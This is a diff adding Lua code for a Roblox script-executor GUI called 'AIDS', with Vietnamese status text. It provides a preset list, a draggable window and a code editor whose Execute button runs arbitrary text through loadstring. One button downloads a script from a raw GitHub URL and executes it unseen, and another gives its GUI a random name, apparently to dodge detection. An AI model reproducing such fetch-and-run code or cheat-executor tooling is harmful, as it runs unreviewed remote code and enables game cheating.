+	listHolder.CanvasSize = UDim2.new(0, 0, 0, math.max(totalHeight, 412))
+end
+
+local function populateScriptList()
+	local listHolder = LMG2L["ScrollingFram_16"]
+	local editorBox = LMG2L["TextBox_27"]
+	local statusLabel = LMG2L["TextLabel2_1d"]
+
+	for _, child in ipairs(listHolder:GetChildren()) do
+		if child:IsA("TextButton") then
+			child:Destroy()
+		end
+	end
+
+	for index, item in ipairs(ScriptPresets) do
+		local btn = Instance.new("TextButton")
+		btn.Name = "ScriptItem_" .. tostring(index)
+		btn.LayoutOrder = index
+		btn.Size = UDim2.new(1, -12, 0, 32)
+		btn.BackgroundColor3 = Color3.fromRGB(235, 235, 235)
+		btn.BorderColor3 = Color3.fromRGB(190, 190, 190)
+		btn.BorderSizePixel = 1
+		btn.TextSize = 12
+		btn.FontFace = Font.new([[rbxasset://fonts/families/Arial.json]], Enum.FontWeight.Bold, Enum.FontStyle.Normal)
+		btn.TextColor3 = Color3.fromRGB(25, 25, 25)
+		btn.Text = item.Name
+		btn.Parent = listHolder
+
+		btn.MouseButton1Click:Connect(function()
+			editorBox.Text = item.Code
+			statusLabel.Text = "> Đã hiện script: " .. item.Name
+		end)
+	end
+
+	LMG2L["ScriptListLayout"]:GetPropertyChangedSignal("AbsoluteContentSize"):Connect(updateRightListCanvas)
+	task.defer(updateRightListCanvas)
+end
+
+populateScriptList()
+
+
+-- Players.dirga_officia.PlayerGui.AIDS.Lobby.dragg
+local function C_8()
+	local script = LMG2L["dragg_8"];
+	local UserInputService = game:GetService("UserInputService")
+	local runService = game:GetService("RunService")
+
+	local gui = script.Parent
+
+	local dragging
+	local dragInput
+	local dragStart
+	local startPos
+
+	function Lerp(a, b, m)
+		return a + (b - a) * m
+	end
+
+	local lastMousePos
+	local lastGoalPos
+	local DRAG_SPEED = 8
+
+	function Update(dt)
+		if not startPos then return end
+		if not dragging and lastGoalPos then
+			gui.Position = UDim2.new(
+				startPos.X.Scale,
+				Lerp(gui.Position.X.Offset, lastGoalPos.X.Offset, dt * DRAG_SPEED),
+				startPos.Y.Scale,
+				Lerp(gui.Position.Y.Offset, lastGoalPos.Y.Offset, dt * DRAG_SPEED)
+			)
+			return
+		end
+
+		local delta = (lastMousePos - UserInputService:GetMouseLocation())
+		local xGoal = (startPos.X.Offset - delta.X)
+		local yGoal = (startPos.Y.Offset - delta.Y)
+		lastGoalPos = UDim2.new(startPos.X.Scale, xGoal, startPos.Y.Scale, yGoal)
+		gui.Position = UDim2.new(
+			startPos.X.Scale,
+			Lerp(gui.Position.X.Offset, xGoal, dt * DRAG_SPEED),
+			startPos.Y.Scale,
+			Lerp(gui.Position.Y.Offset, yGoal, dt * DRAG_SPEED)
+		)
+	end
+
+	gui.InputBegan:Connect(function(input)
+		if input.UserInputType == Enum.UserInputType.MouseButton1 or input.UserInputType == Enum.UserInputType.Touch then
+			dragging = true
+			dragStart = input.Position
+			startPos = gui.Position
+			lastMousePos = UserInputService:GetMouseLocation()
+
+			input.Changed:Connect(function()
+				if input.UserInputState == Enum.UserInputState.End then
+					dragging = false
+				end
+			end)
+		end
+	end)
+
+	runService.Heartbeat:Connect(Update)
+end;
+task.spawn(C_8);
+
+-- Players.dirga_officia.PlayerGui.AIDS.Lobby.INFO.Reads
+local function C_b()
+	local script = LMG2L["Reads_b"];
+	print("AIDS Windows10Engine64Bit//Run//DLL")
+end;
+task.spawn(C_b);
+
+-- Players.dirga_officia.PlayerGui.AIDS.Lobby.Main.Tabs.Clear.LocalScript
+local function C_15()
+	local script = LMG2L["LocalScript_15"];
+	script.Parent.MouseButton1Click:Connect(function()
+		script.Parent.Parent:WaitForChild("ScrollingFrame").TextBox.Text = ""
+	end)
+end;
+task.spawn(C_15);
+
+-- Players.dirga_officia.PlayerGui.AIDS.Lobby.Main.Tabs.Execute.Exe
+local function C_18()
+	local script = LMG2L["Exe_18"];
+	local statusLabel = LMG2L["TextLabel2_1d"]
+
+	script.Parent.MouseButton1Click:Connect(function()
+		local sourceCode = script.Parent.Parent:WaitForChild("ScrollingFrame").TextBox.Text
+		if sourceCode:match("^%s*$") then
+			statusLabel.Text = "> TextBox đang trống"
+			return
+		end
+
+		if type(loadstring) ~= "function" then
+			statusLabel.Text = "> Môi trường hiện tại không hỗ trợ loadstring"
+			return
+		end
+
+		local compiled, compileErr = loadstring(sourceCode)
+		if not compiled then
+			statusLabel.Text = "> Lỗi cú pháp: " .. tostring(compileErr)
+			return
+		end
+
+		local ok, runErr = pcall(compiled)
+		if ok then
+			statusLabel.Text = "> Đã chạy script thành công"
+		else
+			statusLabel.Text = "> Lỗi khi chạy: " .. tostring(runErr)
+		end
+	end)
+end;
+task.spawn(C_18);
+
+-- Players.dirga_officia.PlayerGui.AIDS.Lobby.Main.Tabs.Inject.Yey
+local function C_21()
+	local script = LMG2L["Yey_21"];
+	local statusLabel = LMG2L["TextLabel2_1d"]
+
+	script.Parent.MouseButton1Click:Connect(function()
+		statusLabel.Text = "> Inject hiệu ứng kích hoạt"
+
+		local gui = Instance.new("ScreenGui")
+		gui.Parent = game:GetService("Players").LocalPlayer:WaitForChild("PlayerGui")
+
+		local chars = "abcdefghijklmnopqrstuvwxyzABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789"
+		local function randomString(length)
+			local s = ""
+			for i = 1, length do
+				local r = math.random(1, #chars)
+				s = s .. chars:sub(r, r)
+			end
+			return s
+		end
+
+		gui.Name = randomString(15)
+
+		local Ball = Instance.new("ImageLabel")
+		Ball.Size = UDim2.new(0, 140, 0, 130)
+		Ball.Position = UDim2.new(-0.14, 0, 0.38, 0)
+		Ball.BackgroundColor3 = Color3.new(0, 0, 0)
+		Ball.ImageColor3 = Color3.new(1, 1, 1)
+		Ball.Image = "rbxassetid://87704566766571"
+		Ball.ImageTransparency = 0
+		Ball.BackgroundTransparency = 1
+		Ball.Parent = gui
+
+		Ball:TweenPosition(UDim2.new(0.42, 0, 0.38, 0), "Out", "Linear", 0.4, false)
+		task.wait(3)
+		Ball:TweenPosition(UDim2.new(0.01, 0, 0.76, 0), "Out", "Sine", 0.7, false)
+		task.wait(1)
+
+		local TweenService = game:GetService("TweenService")
+		local info = TweenInfo.new(1.3, Enum.EasingStyle.Sine, Enum.EasingDirection.InOut)
+		local tweenUp = TweenService:Create(Ball, info, {Rotation = 5})
+		local tweenDown = TweenService:Create(Ball, info, {Rotation = -5})
+
+		task.spawn(function()
+			while Ball.Parent do
+				tweenUp:Play()
+				tweenUp.Completed:Wait()
+				if not Ball.Parent then break end
+				tweenDown:Play()
+				tweenDown.Completed:Wait()
+			end
+		end)
+	end)
+end;
+task.spawn(C_21);
+
+-- Players.dirga_officia.PlayerGui.AIDS.Lobby.Main.Tabs.R6.LocalScript
+local function C_23()
+	local script = LMG2L["LocalScript_23"];
+	local statusLabel = LMG2L["TextLabel2_1d"]
+
+	script.Parent.MouseButton1Click:Connect(function()
+		statusLabel.Text = "> Đang tải R6..."
+		local ok, err = pcall(function()
+			loadstring(game:HttpGet("https://raw.githubusercontent.com/TESTT27W6/Assigment/refs/heads/main/(Lua)%20R6%20V2"))()
+		end)
+		if ok then
+			statusLabel.Text = "> Đã chạy R6"
+		else
+			statusLabel.Text = "> Lỗi tải R6: " .. tostring(err)
+		end
+	end)
+end;
+task.spawn(C_23);
+
+-- Players.dirga_officia.PlayerGui.AIDS.Lobby.Main.Tabs.ScrollingFrame.TextBox.FRR
+local function C_28()
+	local script = LMG2L["FRR_28"];
+	local textBox = script.Parent
+	local lineLabel = textBox.Parent:WaitForChild("TextLabel")
+	local scrollFrame = textBox.Parent
+	local TextService = game:GetService("TextService")
+
+	local function refreshLines()
+		local source = textBox.Text
+		local lines = source:split("\n")
+		local lineCount = math.max(#lines, 1)
+		local lineText = ""
+		for i = 1, lineCount do
+			lineText = lineText .. tostring(i) .. "\n"
+		end
+		lineLabel.Text = lineText
+
+		local maxLineChars = 0
+		for _, line in ipairs(lines) do
+			local cleanLine = line:gsub("\r", ""):gsub("\t", "    ")
+			if #cleanLine > maxLineChars then
+				maxLineChars = #cleanLine
+			end
+		end
+
+		local measuredWidth = maxLineChars * 8 + 48
+		if TextService and TextService.GetTextSize then
+			local ok, bounds = pcall(function()
+				return TextService:GetTextSize(
+					source == "" and " " or source,
+					textBox.TextSize,
+					Enum.Font.Arial,
+					Vector2.new(99999, 99999)
+				)
+			end)
+			if ok and bounds then
+				measuredWidth = bounds.X + 48
+			end
+		end
+
+		local contentWidth = math.max(measuredWidth, 480)
+		local totalHeight = math.max(lineCount * 20, 266)
+
+		textBox.Size = UDim2.new(0, contentWidth, 0, totalHeight)
+		lineLabel.Size = UDim2.new(0, 44, 0, totalHeight)
+		scrollFrame.CanvasSize = UDim2.new(0, 48 + contentWidth, 0, totalHeight)
+	end
+
+	textBox:GetPropertyChangedSignal("Text"):Connect(refreshLines)
+	refreshLines()
+end;
+task.spawn(C_28);
+
+return LMG2L["AIDS_1"], require;
